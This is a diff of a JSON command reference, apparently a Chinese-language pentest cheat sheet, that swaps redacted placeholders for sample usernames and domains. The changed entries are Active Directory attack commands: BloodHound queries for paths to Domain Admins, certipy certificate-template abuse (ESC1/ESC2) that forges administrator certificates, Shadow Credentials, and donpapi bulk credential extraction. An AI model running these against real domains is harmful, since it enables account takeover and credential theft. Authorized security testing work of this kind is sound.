@@ -1937,7 +1937,7 @@
         "syntaxBreakdown": []
       },
       {
-        "command": "MATCH p=shortestPath((n:User)-[*1..]->(m:Group)) WHERE m.name=\"DOMAIN <EMAIL-REDACTED>\" RETURN p",
+        "command": "MATCH p=shortestPath((n:User)-[*1..]->(m:Group)) WHERE m.name=\"DOMAIN ADMINS@DOMAIN.COM\" RETURN p",
         "description": "查询到域管理员的最短路径",
         "platform": "all",
         "syntaxBreakdown": []
@@ -2114,19 +2114,19 @@
     "tags": [],
     "commands": [
       {
-        "command": "certipy find -u <EMAIL-REDACTED> -p password -dc-ip dc_ip",
+        "command": "certipy find -u user@domain.com -p password -dc-ip dc_ip",
         "description": "枚举证书服务",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template Template -upn <EMAIL-REDACTED>",
+        "command": "certipy req -u user@domain.com -p password -ca CA_NAME -template Template -upn Administrator@domain.com",
         "description": "ESC1模板滥用",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template VULNERABLE_TEMPLATE",
+        "command": "certipy req -u user@domain.com -p password -ca CA_NAME -template VULNERABLE_TEMPLATE",
         "description": "ESC2任意用途",
         "platform": "linux",
         "syntaxBreakdown": []
@@ -2144,7 +2144,7 @@
         "syntaxBreakdown": []
       },
       {
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template User -out user.pfx",
+        "command": "certipy req -u user@domain.com -p password -ca CA_NAME -template User -out user.pfx",
         "description": "导出PFX证书",
         "platform": "linux",
         "syntaxBreakdown": []
@@ -2465,7 +2465,7 @@
         "syntaxBreakdown": []
       },
       {
-        "command": "donpapi domain/user:<EMAIL-REDACTED>",
+        "command": "donpapi domain/user:password@targets.txt",
         "description": "批量提取凭证",
         "platform": "linux",
         "syntaxBreakdown": []
@@ -3274,7 +3274,7 @@
         "syntaxBreakdown": []
       },
       {
-        "command": "dnsenum --dnsserver 8.8.8.8 target.com",
+        "command": "dnsenum --dnsserver 198.51.100.8 target.com",
         "description": "指定DNS服务器进行枚举",
         "platform": "all",
         "syntaxBreakdown": []
@@ -4629,7 +4629,7 @@
     "tags": [],
     "commands": [
       {
-        "command": "certipy find -u <EMAIL-REDACTED> -p password -dc-ip dc_ip -enabled -vulnerable",
+        "command": "certipy find -u user@domain.com -p password -dc-ip dc_ip -enabled -vulnerable",
         "description": "枚举可利用的证书模板",
         "platform": "all",
         "syntaxBreakdown": [
@@ -4646,7 +4646,7 @@
         ]
       },
       {
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -template VULN_TEMPLATE -upn <EMAIL-REDACTED>",
+        "command": "certipy req -u user@domain.com -p password -ca CA-NAME -template VULN_TEMPLATE -upn admin@domain.com",
         "description": "ESC1: 利用允许SAN的模板伪造管理员证书",
         "platform": "all",
         "syntaxBreakdown": []
@@ -4658,7 +4658,7 @@
         "syntaxBreakdown": []
       },
       {
-        "command": "certipy shadow auto -u <EMAIL-REDACTED> -p password -account target_user",
+        "command": "certipy shadow auto -u user@domain.com -p password -account target_user",
         "description": "Shadow Credentials攻击获取目标用户凭证",
         "platform": "all",
         "syntaxBreakdown": []
@@ -5020,7 +5020,7 @@
     "tags": [],
     "commands": [
       {
-        "command": "MATCH p=shortestPath((n:User {name:\"<EMAIL-REDACTED>\"})-[*1..]->(m:Group {name:\"DOMAIN <EMAIL-REDACTED>\"})) RETURN p",
+        "command": "MATCH p=shortestPath((n:User {name:\"USER@DOMAIN.COM\"})-[*1..]->(m:Group {name:\"DOMAIN ADMINS@DOMAIN.COM\"})) RETURN p",
         "description": "查找指定用户到域管的最短攻击路径",
         "platform": "all",
         "syntaxBreakdown": []
